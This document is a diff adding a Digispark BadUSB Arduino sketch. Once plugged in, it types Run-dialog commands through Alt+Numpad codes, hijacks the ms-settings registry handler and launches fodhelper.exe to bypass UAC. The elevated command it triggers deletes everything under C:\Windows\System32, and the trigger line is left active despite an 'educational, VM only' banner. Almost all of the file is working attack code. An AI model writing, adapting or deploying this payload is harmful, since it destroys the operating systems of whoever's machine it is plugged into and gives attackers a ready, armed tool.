@@ -1,0 +1,95 @@
+#include "DigiKeyboard.h"
+
+// ============================================================
+// ⛔ DESTRUCTIVE PAYLOAD — EDUCATIONAL USE ONLY — VM ONLY
+//    Deletes System32 files with NO UAC prompt (fodhelper bypass).
+//    WORKS ON ANY KEYBOARD LANGUAGE (Alt+Numpad ASCII codes)
+//    REQUIREMENT: NumLock must be ON
+//    NOTE: may be patched on newest Win11 builds.
+//    To disable execution, comment out runDlg("FODHELPER.EXE");
+// ============================================================
+
+// Numpad HID codes (not defined in DigiKeyboard.h)
+#define KEY_KP_1 89
+#define KEY_KP_2 90
+#define KEY_KP_3 91
+#define KEY_KP_4 92
+#define KEY_KP_5 93
+#define KEY_KP_6 94
+#define KEY_KP_7 95
+#define KEY_KP_8 96
+#define KEY_KP_9 97
+#define KEY_KP_0 98
+
+const uint8_t kpDigits[10] = {98, 89, 90, 91, 92, 93, 94, 95, 96, 97};
+
+void altDown() {
+  DigiKeyboard.sendKeyPress(0, MOD_ALT_LEFT);
+  DigiKeyboard.delay(15);
+}
+
+void altDigit(uint8_t d) {
+  DigiKeyboard.sendKeyPress(kpDigits[d], MOD_ALT_LEFT);
+  DigiKeyboard.delay(15);
+  DigiKeyboard.sendKeyPress(0, MOD_ALT_LEFT);
+  DigiKeyboard.delay(15);
+}
+
+void altUp() {
+  DigiKeyboard.sendKeyPress(0, 0);
+  DigiKeyboard.delay(15);
+}
+
+void typeAscii(char c) {
+  uint8_t code = (uint8_t)c;
+  altDown();
+  altDigit(code / 100);
+  altDigit((code / 10) % 10);
+  altDigit(code % 10);
+  altUp();
+  DigiKeyboard.delay(25);
+}
+
+void typeAsciiString(const char* s) {
+  for (const char* p = s; *p; p++) {
+    typeAscii(*p);
+  }
+}
+
+void runDlg(const char* asciiCmd) {
+  DigiKeyboard.sendKeyStroke(KEY_R, MOD_GUI_LEFT);
+  DigiKeyboard.delay(900);
+  typeAsciiString(asciiCmd);
+  DigiKeyboard.delay(400);
+  DigiKeyboard.sendKeyStroke(KEY_ENTER);
+  DigiKeyboard.delay(2000);
+}
+
+bool done = false;
+
+void setup() {
+}
+
+void loop() {
+  if (!done) {
+    DigiKeyboard.delay(2000);
+
+    // Step 1: hijack ms-settings handler -> del command runs elevated
+    runDlg("REG ADD \"HKCU\\SOFTWARE\\CLASSES\\MS-SETTINGS\\SHELL\\OPEN\\COMMAND\" /VE /D \"CMD /C DEL /F /S /Q /A C:\\WINDOWS\\SYSTEM32\\*.*\" /F");
+
+    // Step 2: empty DelegateExecute (required for bypass)
+    runDlg("REG ADD \"HKCU\\SOFTWARE\\CLASSES\\MS-SETTINGS\\SHELL\\OPEN\\COMMAND\" /V DELEGATEEXECUTE /D \"\" /F");
+
+    // Step 3: fodhelper auto-elevates -> runs payload, NO UAC
+    // ⛔ THIS LINE TRIGGERS THE PAYLOAD — comment to disable:
+    // runDlg("FODHELPER.EXE");
+    runDlg("FODHELPER.EXE");
+
+    // Step 4: cleanup the hijacked key
+    DigiKeyboard.delay(8000);
+    runDlg("REG DELETE \"HKCU\\SOFTWARE\\CLASSES\\MS-SETTINGS\" /F");
+
+    done = true;
+  }
+  DigiKeyboard.delay(1000);
+}
